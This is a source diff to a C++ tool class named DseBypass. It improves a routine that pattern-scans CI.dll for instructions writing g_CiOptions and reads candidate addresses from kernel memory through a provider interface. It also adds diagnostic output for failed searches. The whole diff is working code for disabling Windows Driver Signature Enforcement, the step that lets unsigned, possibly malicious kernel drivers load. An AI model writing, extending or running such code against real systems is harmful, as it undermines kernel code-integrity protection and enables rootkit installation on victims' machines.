@@ -306,28 +306,65 @@ bool DseBypass::FindCiOptions()
     ULONG codeRva = nt->OptionalHeader.BaseOfCode;
 
     /*
-     * Pattern: mov dword ptr [rip+????], esi
-     * Hex:     89 35 XX XX XX XX
-     * This is where CiInitialize stores the initial value into g_CiOptions.
+     * Scan CI.dll for instructions that write to g_CiOptions.
+     * Different Windows versions use different register encodings:
+     *   89 35 XX XX XX XX  = mov [rip+off], esi
+     *   89 3D XX XX XX XX  = mov [rip+off], edi
+     *   89 0D XX XX XX XX  = mov [rip+off], ecx
+     *   89 1D XX XX XX XX  = mov [rip+off], ebx
+     *   89 15 XX XX XX XX  = mov [rip+off], edx
+     * Also try immediate stores:
+     *   C7 05 XX XX XX XX 06 00 00 00 = mov dword [rip+off], 6
+     *   C7 05 XX XX XX XX 08 00 00 00 = mov dword [rip+off], 8
      */
     ULONG64 found = 0;
     UCHAR* code = base + codeRva;
-    for (ULONG i = 0; i < codeSize - 6; i++) {
-        if (code[i] == 0x89 && code[i + 1] == 0x35) {
-            /* RIP-relative offset */
-            LONG relOff = *(LONG*)(code + i + 2);
-            ULONG64 targetRva = (ULONG64)(codeRva + i + 6) + relOff;
 
-            /* Verify it points to .data section */
-            if (targetRva > codeRva + codeSize && targetRva < nt->OptionalHeader.SizeOfImage) {
-                /* Read the current value at this location in kernel CI.dll */
-                ULONG64 kernelAddr = ciBase + targetRva;
-                ULONG val = 0;
-                if (m_provider->ReadVirtual(kernelAddr, &val, sizeof(val))) {
-                    if (val == 6 || val == 8 || val == 0x0E || val == 0) {
-                        found = kernelAddr;
-                        m_ciOptionsOriginal = val;
-                        break;
+    /* Phase 1: try all mov [rip+off], reg32 encodings */
+    static const UCHAR regBytes[] = { 0x35, 0x3D, 0x0D, 0x1D, 0x15, 0x25 };
+    for (int r = 0; r < _countof(regBytes) && !found; r++) {
+        for (ULONG i = 0; i + 6 <= codeSize && !found; i++) {
+            if (code[i] == 0x89 && code[i + 1] == regBytes[r]) {
+                LONG relOff = *(LONG*)(code + i + 2);
+                ULONG64 targetRva = (ULONG64)(codeRva + i + 6) + relOff;
+
+                if (targetRva > codeRva + codeSize &&
+                    targetRva < nt->OptionalHeader.SizeOfImage) {
+                    ULONG64 kernelAddr = ciBase + targetRva;
+                    ULONG val = 0;
+                    if (m_provider->ReadVirtual(kernelAddr, &val, sizeof(val))) {
+                        if (val == 6 || val == 8 || val == 0x0E ||
+                            val == 0x26 || val == 0x06 || val == 0) {
+                            found = kernelAddr;
+                            m_ciOptionsOriginal = val;
+                        }
+                    }
+                }
+            }
+        }
+    }
+
+    /* Phase 2: try mov dword [rip+off], imm32 for known CI values */
+    if (!found) {
+        static const ULONG knownVals[] = { 6, 8, 0x0E, 0x26 };
+        for (int v = 0; v < _countof(knownVals) && !found; v++) {
+            for (ULONG i = 0; i + 10 <= codeSize && !found; i++) {
+                if (code[i] == 0xC7 && code[i + 1] == 0x05 &&
+                    *(ULONG*)(code + i + 6) == knownVals[v]) {
+                    LONG relOff = *(LONG*)(code + i + 2);
+                    ULONG64 targetRva = (ULONG64)(codeRva + i + 10) + relOff;
+
+                    if (targetRva > codeRva + codeSize &&
+                        targetRva < nt->OptionalHeader.SizeOfImage) {
+                        ULONG64 kernelAddr = ciBase + targetRva;
+                        ULONG val = 0;
+                        if (m_provider->ReadVirtual(kernelAddr, &val, sizeof(val))) {
+                            if (val == 6 || val == 8 || val == 0x0E ||
+                                val == 0x26 || val == 0x06 || val == 0) {
+                                found = kernelAddr;
+                                m_ciOptionsOriginal = val;
+                            }
+                        }
                     }
                 }
             }
@@ -338,6 +375,23 @@ bool DseBypass::FindCiOptions()
 
     if (!found) {
         std::fprintf(stderr, "[!] Could not locate g_CiOptions in CI.dll.\n");
+        std::fprintf(stderr, "    CI.dll code RVA=0x%X size=0x%X image=0x%X\n",
+                     codeRva, codeSize, nt->OptionalHeader.SizeOfImage);
+        /* Dump first few mov [rip+off] candidates for diagnostics */
+        int dumped = 0;
+        for (ULONG i = 0; i + 6 <= codeSize && dumped < 5; i++) {
+            if (code[i] == 0x89 && (code[i+1] & 0xC7) == 0x05) {
+                LONG relOff = *(LONG*)(code + i + 2);
+                ULONG64 targetRva = (ULONG64)(codeRva + i + 6) + relOff;
+                ULONG64 kAddr = ciBase + targetRva;
+                ULONG val = 0;
+                m_provider->ReadVirtual(kAddr, &val, sizeof(val));
+                std::fprintf(stderr, "    candidate: code+0x%X -> RVA 0x%llX "
+                             "kern 0x%llX val=0x%X\n", i, targetRva, kAddr, val);
+                dumped++;
+            }
+        }
+        FreeLibrary(ciLocal);
         return false;
     }
 
